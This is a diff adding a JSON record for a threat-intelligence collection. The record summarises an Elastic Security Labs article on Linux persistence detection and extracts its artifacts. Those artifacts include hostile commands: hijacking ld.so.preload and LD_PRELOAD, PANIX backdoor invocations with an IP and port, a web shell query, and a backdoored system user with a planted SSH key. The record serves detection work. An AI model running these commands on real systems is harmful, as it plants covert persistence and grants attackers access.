@@ -1,0 +1,321 @@
+{
+ "id": "2025-01-27-elastic-labs-linux-detection-engineering-a-continuation-on-persistence",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Linux Detection Engineering - A Continuation on Persistence Mechanisms",
+ "url": "https://www.elastic.co/security-labs/threat-command/continuation-on-persistence-mechanisms",
+ "published": "2025-01-27",
+ "summary": "This document continues the exploration of Linux detection engineering, emphasizing advancements in monitoring persistence mechanisms. By building on past practices and insights, it provides a roadmap for improving detection strategies in complex environments.",
+ "techniques": [
+  "T1574.006",
+  "T1053",
+  "T1547.006",
+  "T1014",
+  "T1547",
+  "T1505.003",
+  "T1098.004"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/ld.so.conf",
+   "section": "T1574.006 - Hijack Execution Flow: Dynamic Linker Hijacking"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/ld.so.cache",
+   "section": "T1574.006 - Hijack Execution Flow: Dynamic Linker Hijacking"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/ld.so.preload",
+   "section": "T1574.006 - Hijack Execution Flow: Dynamic Linker Hijacking"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/custom_library.so",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/custom_libs",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo 'export LD_PRELOAD=/tmp/malicious_library.so' >> ~/.bashrc",
+   "program": "echo",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo 'export LD_LIBRARY_PATH=/tmp/custom_libs' >> ~/.bashrc",
+   "program": "echo",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/ld.so.conf.d",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "gcc -shared -o /lib/malicious/libhack.so -fPIC /tmp/hack.c",
+   "program": "gcc",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cp malicious_libc.so /lib/malicious/libc.so.6",
+   "program": "cp",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"/lib/malicious\" >> /etc/ld.so.conf",
+   "program": "echo",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "gcc -shared -o /lib/malicious/libhack.so -fPIC hack.c",
+   "program": "gcc",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"/lib/malicious/libhack.so\" >> /etc/ld.so.preload",
+   "program": "echo",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/profile",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/bash.bashrc",
+   "section": "T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "gcc -shared -fPIC -o $preload_lib $preload_source -ldl",
+   "program": "gcc",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"Compilation failed. Exiting.\"",
+   "program": "echo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo $preload_lib >> $preload_file",
+   "program": "echo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[+] Backdoor added to /etc/ld.so.preload for persistence.\"",
+   "program": "echo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[!] Backdoor already present in /etc/ld.so.preload.\"",
+   "program": "echo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --ld-preload --ip 192.168.1.1 --port 2016 --binary ls",
+   "program": "sudo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/preload/preload_backdoor.c",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --revert ld-preload",
+   "program": "sudo",
+   "section": "Persistence through T1574.006 - Dynamic Linker Hijacking: LD_PRELOAD"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/modules",
+   "section": "T1547.006 - Boot or Logon Autostart Execution: Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/modules-load.d",
+   "section": "T1547.006 - Boot or Logon Autostart Execution: Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/init.d",
+   "section": "T1547.006 - Boot or Logon Autostart Execution: Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc.d",
+   "section": "T1547.006 - Boot or Logon Autostart Execution: Kernel Modules and Extensions"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --lkm --default --ip 192.168.1.1 --port 2017",
+   "program": "sudo",
+   "section": "Persistence through T1547.006 - Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/lkm/panix.c",
+   "section": "Persistence through T1547.006 - Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/lkm/Makefile",
+   "section": "Persistence through T1547.006 - Kernel Modules and Extensions"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --revert lkm",
+   "program": "sudo",
+   "section": "Persistence through T1547.006 - Kernel Modules and Extensions"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/var/www/html",
+   "section": "T1505.003 - Web Shell - PHP & Python"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo firewall-cmd --add-port=8080/tcp --permanent",
+   "program": "sudo",
+   "section": "Persistence through T1505.003 - Web Shell: PHP & Python"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo firewall-cmd --reload",
+   "program": "sudo",
+   "section": "Persistence through T1505.003 - Web Shell: PHP & Python"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl http://192.168.1.100:8080/cmd.php?cmd=whoami",
+   "program": "curl",
+   "section": "Persistence through T1505.003 - Web Shell: PHP & Python"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod 755 \"$home_dir/.ssh\" # Set directory permissions to be accessible by others",
+   "program": "chmod",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"$key\" > \"$home_dir/.ssh/authorized_keys\"",
+   "program": "echo",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod 644 \"$home_dir/.ssh/authorized_keys\" # Set file permissions to be readable by others",
+   "program": "chmod",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cp /bin/dash \"/usr/sbin/nologin \"",
+   "program": "cp",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sed -i \"/^$username:/s|:/usr/sbin/nologin$|:/usr/sbin/nologin |\" /etc/passwd",
+   "program": "sed",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"nologin \" >> /etc/shells",
+   "program": "echo",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[+] Added 'nologin ' to /etc/shells\"",
+   "program": "echo",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[+] 'nologin ' already exists in /etc/shells. Skipping.\"",
+   "program": "echo",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "ssh news@192.168.31.129",
+   "program": "ssh",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --revert backdoor-system-user",
+   "program": "sudo",
+   "section": "Persistence through T1098.004 - SSH Authorized Keys: Backdoored System Users"
+  }
+ ]
+}
